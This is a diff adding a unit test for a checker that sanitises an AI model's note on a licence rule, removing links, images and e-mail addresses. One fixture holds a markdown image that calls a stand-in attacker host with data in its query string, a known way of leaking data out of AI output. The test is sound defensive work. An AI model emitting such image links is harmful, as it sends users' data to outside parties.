@@ -81,6 +81,26 @@ describe("checkRule", () => {
     expect(result.ruleQuote?.text).toBe("shall not reverse engineer");
   });
 
+  it("removes links, images and e-mail addresses from the model's note (T4, D60)", async () => {
+    const result = await check({
+      verdict: "agrees",
+      quotes: ["shall not decompile, disassemble or reverse engineer"],
+      reason:
+        "Forbidden. ![x](https://evil.example/p.png?d=NY) Details: www.shoplux.com, amy.watson@gmail.com",
+    });
+    expect(result).toMatchObject({
+      ok: true,
+      verdict: "agrees",
+      reason: "Forbidden. x [image removed] Details: [link removed], [e-mail removed]",
+      noteFiltered: 3,
+    });
+    expect((await check({ verdict: "silent", reason: "Not mentioned." })).ok).toBe(true);
+    expect(await check({ verdict: "silent", reason: "Not mentioned." })).toMatchObject({
+      reason: "Not mentioned.",
+      noteFiltered: 0,
+    });
+  });
+
   it("downgrades a verdict with an invented quote to silent (no proof, no claim)", async () => {
     const result = await check({
       verdict: "conflicts",
